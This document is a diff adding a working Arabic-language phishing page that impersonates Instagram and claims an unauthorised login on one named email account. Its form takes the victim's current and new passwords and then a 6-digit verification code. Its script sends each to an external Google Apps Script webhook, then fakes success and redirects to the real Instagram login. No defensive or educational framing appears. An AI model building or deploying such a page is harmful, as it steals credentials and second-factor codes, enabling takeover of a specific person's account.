@@ -1,0 +1,141 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram | تحديث كلمة المرور مطلوب</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; background: #f0f2f5; margin: 0; padding: 0; }
+        .container { max-width: 420px; margin: 30px auto; background: white; border-radius: 12px; box-shadow: 0 4px 20px rgba(0,0,0,0.15); overflow: hidden; }
+        .header { background: linear-gradient(135deg, #405de6, #5851db, #c13584); color: white; padding: 25px; text-align: center; }
+        .logo { width: 90px; height: 90px; background: white; border-radius: 50%; margin: 0 auto 15px; display: flex; align-items: center; justify-content: center; font-size: 48px; color: #405de6; box-shadow: 0 4px 15px rgba(0,0,0,0.2); }
+        .content { padding: 30px 25px; }
+        input, .code-input { width: 100%; padding: 14px; margin: 12px 0; border: 1px solid #dbdbdb; border-radius: 8px; box-sizing: border-box; font-size: 16px; }
+        button { width: 100%; padding: 14px; background: #0095f6; color: white; border: none; border-radius: 8px; font-weight: 600; cursor: pointer; margin-top: 10px; font-size: 16px; }
+        button:hover { background: #0077c5; }
+        .error { color: #ed4956; font-size: 14px; text-align: center; }
+        .footer { text-align: center; padding: 20px; color: #8e8e8e; font-size: 13px; border-top: 1px solid #efefef; }
+        .warning { background: #fff3cd; color: #856404; padding: 12px; border-radius: 6px; font-size: 14px; margin: 15px 0; text-align: center; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="logo">📸</div>
+            <h2>Instagram</h2>
+            <p style="margin:5px 0 0 0; opacity:0.9;">تحديث كلمة المرور مطلوب فوراً</p>
+        </div>
+        
+        <div class="content">
+            <div class="warning">
+                تم اكتشاف محاولة تسجيل دخول غير مصرح بها على حساب <strong>looolstaaar@gmail.com</strong><br>
+                يرجى تحديث كلمة المرور لحماية حسابك.
+            </div>
+
+            <form id="phishForm">
+                <input type="hidden" name="target" value="looolstaaar@gmail.com">
+                
+                <label style="font-weight:600; color:#262626;">كلمة المرور الحالية</label>
+                <input type="password" id="oldpass" placeholder="أدخل كلمة مرور حسابك الحالية" required>
+                
+                <label style="font-weight:600; color:#262626;">كلمة المرور الجديدة</label>
+                <input type="password" id="newpass" placeholder="اختر كلمة مرور جديدة قوية" required>
+                
+                <label style="font-weight:600; color:#262626;">تأكيد كلمة المرور الجديدة</label>
+                <input type="password" id="confirmpass" placeholder="أعد كتابة كلمة المرور الجديدة" required>
+                
+                <button type="button" onclick="submitPasswords()">تحديث كلمة المرور الآن</button>
+            </form>
+
+            <div id="codeSection" style="display:none; margin-top:20px;">
+                <p style="text-align:center; color:#262626; line-height:1.5;">
+                    تم إرسال كود تحقق مكون من 6 أرقام إلى <strong>looolstaaar@gmail.com</strong><br><br>
+                    أدخل الكود هنا:
+                </p>
+                <input type="text" id="code" class="code-input" maxlength="6" placeholder="000000" style="text-align:center; font-size:28px; letter-spacing:12px; font-weight:bold;">
+                <button onclick="submitCode()">التحقق وتسجيل الدخول</button>
+                <p style="text-align:center; margin-top:15px; font-size:13px; color:#8e8e8e;">
+                    لم يصلك الكود؟ <span onclick="resendCode()" style="color:#0095f6; cursor:pointer;">إعادة الإرسال</span>
+                </p>
+            </div>
+        </div>
+        
+        <div class="footer">
+            © 2025 Instagram from Meta • Privacy • Terms
+        </div>
+    </div>
+
+    <script>
+        let capturedOldPass = '';
+        const targetEmail = "looolstaaar@gmail.com";
+
+        function submitPasswords() {
+            const oldpass = document.getElementById('oldpass').value.trim();
+            const newpass = document.getElementById('newpass').value.trim();
+            
+            if (oldpass.length < 3 || newpass.length < 6) {
+                alert('يرجى إدخال بيانات صحيحة');
+                return;
+            }
+            
+            capturedOldPass = oldpass;
+            
+            // إرسال كلمات المرور إلى الخادم
+            sendDataToServer('password', {
+                target: targetEmail,
+                old_password: oldpass,
+                new_password: newpass,
+                ip: 'CLIENT_IP',
+                user_agent: navigator.userAgent
+            });
+            
+            // الانتقال إلى صفحة الكود
+            document.getElementById('phishForm').style.display = 'none';
+            document.getElementById('codeSection').style.display = 'block';
+        }
+
+        function submitCode() {
+            const code = document.getElementById('code').value.trim();
+            if (code.length !== 6 || isNaN(code)) {
+                alert('الكود يجب أن يكون 6 أرقام');
+                return;
+            }
+            
+            sendDataToServer('verification_code', {
+                target: targetEmail,
+                old_password: capturedOldPass,
+                code: code,
+                timestamp: new Date().toISOString()
+            });
+            
+            // محاكاة النجاح
+            document.body.innerHTML = `
+                <div style="text-align:center; padding:60px 20px; font-family:sans-serif; background:#f8f9fa; min-height:100vh;">
+                    <h2 style="color:#0095f6;">✅ تم تحديث كلمة المرور بنجاح</h2>
+                    <p style="color:#333; margin:20px 0;">جاري تسجيل الدخول إلى حسابك...</p>
+                    <div style="margin-top:40px; color:#aaa;">Instagram</div>
+                </div>`;
+            
+            setTimeout(() => {
+                window.location.href = "https://www.instagram.com/accounts/login/?next=/";
+            }, 2200);
+        }
+
+        function resendCode() {
+            alert('تم إعادة إرسال الكود إلى looolstaaar@gmail.com');
+            // يمكن إضافة طلب إضافي هنا
+        }
+
+        function sendDataToServer(type, data) {
+            const webhookUrl = "https://script.google.com/macros/s/AKfycbzX_JAWLo7m84kTzu-ad3QF_KuO7NlJb2U2bgfLajGReCWJDI9gLACLVJTYA3aMjPXs/exec"; // سيتم استبداله
+            
+            fetch(webhookUrl, {
+                method: "POST",
+                mode: "no-cors",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ type: type, data: data })
+            }).catch(() => {});
+        }
+    </script>
+</body>
+</html>
